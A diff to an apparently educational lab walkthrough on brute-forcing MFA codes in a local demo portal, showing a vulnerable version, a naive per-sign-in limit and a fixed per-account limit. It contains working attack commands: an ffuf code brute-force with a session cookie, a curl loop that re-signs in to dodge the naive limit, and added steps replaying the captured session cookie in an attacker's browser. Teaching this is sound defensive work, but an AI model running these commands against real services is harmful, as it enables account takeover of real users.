@@ -57,13 +57,19 @@ redirect (`-mc 303`), which only the right code gets:
 ffuf -s -t 4 -w /opt/wordlists/codes-3.txt -u http://portal:3000/v/mfa-code-brute-force/vulnerable/login/code -X POST -H 'Content-Type: application/x-www-form-urlencoded' -H "Cookie: nordvik_portal_session=$(awk '$6=="nordvik_portal_session"{print $7}' ~/vulnerable.jar)" -d 'code=FUZZ' -mc 303
 ```
 
-One code, found in seconds. The session in the jar is now signed in:
+One code, found in seconds. The session in the jar is now signed in. Hand it to the attacker's page
+and open it in the Victim pane, the attacker's own browser:
 
 ```attacker-terminal
-curl -s -b ~/vulnerable.jar http://portal:3000/v/mfa-code-brute-force/vulnerable/invoices | grep -o 'Welcome back, [^<]*'
+/opt/tools/jar-cookie.py ~/vulnerable.jar nordvik_portal_session | /opt/tools/use-cookie.py mfa-code-brute-force/vulnerable
 ```
 
-`Welcome back, erik.lund`. Erik got an email with a code he never asked for, and that is all.
+```attacker-web
+phish/use-cookie-mfa-code-brute-force
+```
+
+`Welcome back, erik.lund`: Erik's invoices, with no code of his. Erik got an email with a code he never
+asked for, and that is all.
 
 **2. Naive fix.** Switch to *Naive fix* (press `2`). Sign in as Erik in the Victim pane again and
 enter five wrong codes: the fifth gets "Too many wrong codes. Sign in again." and no form. The
@@ -87,10 +93,14 @@ every five guesses. Two hundred sign-ins cover all thousand codes:
 i=0; for c in $(seq -w 000 999); do [ $((i % 5)) = 0 ] && curl -s -c ~/naive.jar -o /dev/null -X POST http://portal:3000/v/mfa-code-brute-force/naive/login -d customer=erik.lund -d secret=lingonberry-2021; i=$((i+1)); curl -s -b ~/naive.jar -o /dev/null -w "%{http_code} $c\n" -X POST http://portal:3000/v/mfa-code-brute-force/naive/login/code -d code=$c | grep '^303' && break; done
 ```
 
-`303 …`: the code, and the jar's session is signed in:
+`303 …`: the code, and the jar's session is signed in. The same two steps:
 
 ```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/mfa-code-brute-force/naive/invoices | grep -o 'Welcome back, [^<]*'
+/opt/tools/jar-cookie.py ~/naive.jar nordvik_portal_session | /opt/tools/use-cookie.py mfa-code-brute-force/naive
+```
+
+```attacker-web
+phish/use-cookie-mfa-code-brute-force
 ```
 
 `Welcome back, erik.lund`. The limit was per sign-in, and signing in is free.
@@ -116,9 +126,20 @@ i=0; for c in $(seq -w 000 999); do [ $((i % 5)) = 0 ] && curl -s -c ~/fixed.jar
 ```
 
 Every sign-in gets a new code, and after the third in 15 minutes there are no more. The loop sends
-its sign-ins to `/dev/null`, so the refusal is silent here; sign in as Erik in the Victim pane now
-to see it: "Too many sign-in attempts. Try again in 15 minutes." Fifteen guesses per quarter hour
-against a million codes.
+its sign-ins to `/dev/null`, so the refusal is silent here. Hand the jar's session to the attacker's
+page anyway and open it in the Victim pane:
+
+```attacker-terminal
+/opt/tools/jar-cookie.py ~/fixed.jar nordvik_portal_session | /opt/tools/use-cookie.py mfa-code-brute-force/fixed
+```
+
+```attacker-web
+phish/use-cookie-mfa-code-brute-force
+```
+
+The portal sends the session back to the sign-in: it never got past the code. Sign in as Erik in the
+Victim pane to see the limit: "Too many sign-in attempts. Try again in 15 minutes." Fifteen guesses per
+quarter hour against a million codes.
 
 ## Why
 
